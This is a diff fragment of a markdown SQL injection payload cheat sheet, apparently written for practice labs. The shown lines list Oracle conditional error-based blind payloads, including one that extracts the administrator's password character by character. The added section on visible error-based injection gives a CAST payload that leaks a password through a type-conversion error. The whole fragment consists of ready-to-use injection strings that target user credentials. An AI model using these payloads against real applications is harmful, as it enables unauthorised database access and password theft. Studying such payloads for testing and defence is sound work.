@@ -31,3 +31,5 @@
   - True: `' AND (SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE 'a' END FROM dual)='a`
   - False: `' AND (SELECT CASE WHEN (1=2) THEN TO_CHAR(1/0) ELSE 'a' END FROM dual)='a`
 - **Extract Password (Oracle):** `' AND (SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE 'a' END FROM users WHERE username='administrator' AND SUBSTR(password,1,1)='a')='a`
+## 7. Visible Error-Based SQL Injection
+- **Leak Data via Type Conversion (`CAST`):** `' AND 1=CAST((SELECT password FROM users LIMIT 1) AS int)--`
